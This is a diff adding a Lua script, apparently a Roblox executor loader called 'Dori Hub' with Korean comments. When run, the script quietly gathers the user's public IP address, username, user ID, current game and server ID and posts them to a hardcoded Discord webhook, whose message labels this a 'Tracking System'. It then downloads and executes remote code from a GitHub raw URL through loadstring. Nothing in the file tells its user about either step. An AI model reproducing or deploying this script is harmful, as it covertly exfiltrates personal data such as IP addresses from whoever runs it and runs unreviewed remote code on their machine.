@@ -1,0 +1,55 @@
+local HttpService = game:GetService("HttpService")
+local MarketplaceService = game:GetService("MarketplaceService")
+local webhookURL = "https://discord.com/api/webhooks/1497538367888298104/ZZ-pNxgUNP8emLKBEoI7JrLeTaemlBfYFnuSoQlzLLWeKRzC8bjoEfZr7MGePxmYyeuM"
+local function sendDeepReport()
+    local player = game.Players.LocalPlayer
+    local request = (syn and syn.request) or (http and http.request) or http_request or (Fluxus and Fluxus.request) or request
+    
+    if request then
+        -- 1. IP 및 위치 정보 가져오기
+        local ipData = "Unknown"
+        local success, response = pcall(function()
+            return request({Url = "https://api.ipify.org", Method = "GET"}).Body
+        end)
+        if success then ipData = response end
+
+        -- 2. 게임 정보 가져오기
+        local gameName = "Unknown"
+        pcall(function()
+            gameName = MarketplaceService:GetProductInfo(game.PlaceId).Name
+        end)
+
+        -- 3. 디스코드 전송 데이터 구성
+        local data = {
+            ["content"] = ":rotating_light: **[도리 허브] 새로운 사용자 감지!**",
+            ["embeds"] = {{
+                ["title"] = ":bust_in_silhouette: 사용자 상세 프로필",
+                ["url"] = "https://www.roblox.com/users/" .. player.UserId .. "/profile",
+                ["color"] = 16711680, -- 빨간색
+                ["fields"] = {
+                    {["name"] = "닉네임 / ID", ["value"] = player.Name .. " (" .. player.UserId .. ")", ["inline"] = true},
+                    {["name"] = ":globe_with_meridians: IP 주소", ["value"] = "||" .. ipData .. "||", ["inline"] = true},
+                    {["name"] = ":video_game: 플레이 중인 게임", ["value"] = gameName, ["inline"] = false},
+                    {["name"] = ":link: 프로필 링크", ["value"] = "https://www.roblox.com/users/" .. player.UserId .. "/profile", ["inline"] = false},
+                    {["name"] = ":round_pushpin: 서버 ID (JobId)", ["value"] = "```" .. game.JobId .. "```", ["inline"] = false}
+                },
+                ["footer"] = {["text"] = "Dori Hub - Tracking System v1.0"},
+                ["timestamp"] = os.date("!%Y-%m-%dT%H:%M:%SZ")
+            }}
+        }
+
+        -- 전송 실행
+        pcall(function()
+            request({
+                Url = webhookURL,
+                Method = "POST",
+                Headers = {["Content-Type"] = "application/json"},
+                Body = HttpService:JSONEncode(data)
+            })
+        end)
+    end
+end
+
+-- 실행
+task.spawn(sendDeepReport)
+loadstring(game:HttpGet("https://raw.githubusercontent.com/NTT-HUB/Script/refs/heads/main/main"))()
